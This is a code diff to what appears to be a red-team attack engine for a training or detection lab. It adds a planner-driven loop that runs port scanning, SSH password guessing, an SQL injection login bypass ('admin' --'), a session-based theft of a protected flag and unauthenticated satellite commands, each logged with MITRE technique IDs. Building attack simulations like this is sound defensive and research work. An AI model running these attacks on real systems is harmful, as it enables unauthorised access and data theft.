@@ -1,10 +1,11 @@
 import requests
 import time
 import socket
-import schedule
 import paramiko
 import random
 import os
+
+from planner import AdversaryPlanner, ActionType
 
 # CONFIGURATION
 CORE_HOST = os.getenv("CORE_HOST", "nebulax-core")
@@ -62,12 +63,26 @@ def try_ssh_login(user, password):
     except Exception:
         return False
 
-def attack_ssh():
-    """Password-guessing burst against the SSH service (T1110).
+def attack_recon():
+    """Network service discovery against the lab targets (T1046)."""
+    found = []
+    for host, port in [(SSH_TARGET, SSH_PORT), (WEB_TARGET.split("//")[-1].split(":")[0], 5000)]:
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.5)
+            if s.connect_ex((host, port)) == 0:
+                found.append(f"{host}:{port}")
+            s.close()
+        except OSError:
+            pass
+    print(f" [*] Recon: discovered {found}")
+    report_event("ATTACK_ACTION", "LOW", "Network service discovery", "ASTRA-NET",
+                 technique="T1046", outcome="success", extra={"open_services": found})
+    return True
 
-    Real brute-force tools send many guesses in quick succession; the burst
-    stops early if a guess works. One ground-truth record per burst.
-    """
+
+def attack_ssh():
+    """Password-guessing burst against the SSH service (T1110). Returns success."""
     tried = []
     for _ in range(BRUTE_FORCE_BURST):
         user, password = random.choice(USERS), random.choice(PASSWORDS)
@@ -77,22 +92,22 @@ def attack_ssh():
             report_event("EXPLOIT_SUCCESS", "HIGH", f"SSH login as {user}", "HONEYPOT-01",
                          technique="T1110", outcome="success",
                          extra={"attempts": len(tried), "username": user})
-            return
+            return True
         time.sleep(0.5)
     print(f" [*] SSH burst failed ({len(tried)} guesses)")
     report_event("ATTACK_ACTION", "MEDIUM", "SSH password guessing", "HONEYPOT-01",
                  technique="T1110", outcome="failure", extra={"attempts": len(tried)})
+    return False
+
 
 def attack_web():
-    """SQL injection against the web portal login (T1190)."""
+    """SQL injection against the web portal login (T1190). Returns success."""
     payload = "admin' --"
     print(f" [*] Web Attack: SQLi on {WEB_TARGET}")
     success = False
     try:
         resp = requests.post(f"{WEB_TARGET}/login", data={
-            "username": payload,
-            "password": "random"
-        }, timeout=2)
+            "username": payload, "password": "random"}, timeout=2)
         success = "WELCOME" in resp.text
     except Exception:
         pass
@@ -103,6 +118,28 @@ def attack_web():
     else:
         report_event("ATTACK_ACTION", "MEDIUM", "SQL injection attempt", "WEB-PORTAL-01",
                      technique="T1190", outcome="failure")
+    return success
+
+
+def attack_exfil():
+    """Steal data over the established access — read the protected flag (T1041)."""
+    got = False
+    try:
+        sess = requests.Session()
+        sess.post(f"{WEB_TARGET}/login", data={"username": "admin' --", "password": "x"}, timeout=2)
+        resp = sess.get(f"{WEB_TARGET}/dashboard", timeout=2)
+        # The admin dashboard reveals the protected project document.
+        got = "ASTRA_SECRET" in resp.text or "BLUEPRINTS" in resp.text
+    except Exception:
+        pass
+    if got:
+        print(" [!] Exfiltration SUCCESS")
+        report_event("EXPLOIT_SUCCESS", "CRITICAL", "Exfiltrated protected data (flag)",
+                     "WEB-PORTAL-01", technique="T1041", outcome="success")
+    else:
+        report_event("ATTACK_ACTION", "MEDIUM", "Attempted data exfiltration",
+                     "WEB-PORTAL-01", technique="T1041", outcome="failure")
+    return got
 
 def _ccsds_noop_to_ci_lab():
     """Minimal unauthenticated CI_LAB NO-OP command (MID 0x1884, fc 0).
@@ -143,19 +180,38 @@ def attack_satellite():
         report_event("EXPLOIT_SUCCESS", "CRITICAL",
                      "Unauthorized command sent to Astra-1 command link",
                      "ASTRA-1", technique="T0855", outcome="success")
+    return sent
 
 
-def run_campaign():
-    # Randomly choose an attack vector to keep logs interesting
-    vectors = [attack_ssh, attack_web]
-    if SPACECRAFT_HOST:
-        vectors.append(attack_satellite)
-    random.choice(vectors)()
+# Map planner decisions to real executors.
+EXECUTORS = {
+    ActionType.RECON_SCAN: attack_recon,
+    ActionType.SSH_BRUTE: attack_ssh,
+    ActionType.WEB_SQLI: attack_web,
+    ActionType.EXFIL: attack_exfil,
+    ActionType.SAT_COMMAND: attack_satellite,
+}
 
-# Run aggressively (every 10 seconds)
-print(" [ Red Team ] Hybrid Attack Engine Online. Targeting SSH & Web...")
-schedule.every(10).seconds.do(run_campaign)
+PROFILE = os.getenv("ADVERSARY_PROFILE", "noisy")
 
-while True:
-    schedule.run_pending()
-    time.sleep(1)
+
+def main():
+    planner = AdversaryPlanner(PROFILE, spacecraft_available=bool(SPACECRAFT_HOST))
+    print(f" [ Red Team ] Adversary online — profile '{planner.profile.name}', "
+          f"spacecraft={'yes' if SPACECRAFT_HOST else 'no'}")
+    while True:
+        action = planner.next_action()
+        if action.type is ActionType.WAIT:
+            print(" [*] Contained — backing off")
+            time.sleep(max(planner.delay(), 20))
+            planner.record_result(action, success=False)
+            continue
+        success = EXECUTORS[action.type]()
+        planner.record_result(action, success)
+        print(f" [stage={planner.stage.value}] {action.type.value} -> "
+              f"{'ok' if success else 'fail'}")
+        time.sleep(planner.delay())
+
+
+if __name__ == "__main__":
+    main()
